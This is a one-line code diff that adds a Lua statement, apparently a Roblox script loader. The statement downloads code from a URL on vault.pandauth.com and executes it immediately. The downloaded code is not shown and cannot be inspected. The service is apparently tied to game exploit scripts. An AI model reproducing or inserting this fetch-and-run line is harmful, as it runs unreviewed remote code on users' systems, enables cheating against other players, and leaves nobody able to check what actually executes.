@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://vault.pandauth.com/vss/96328f26422a9353"))()
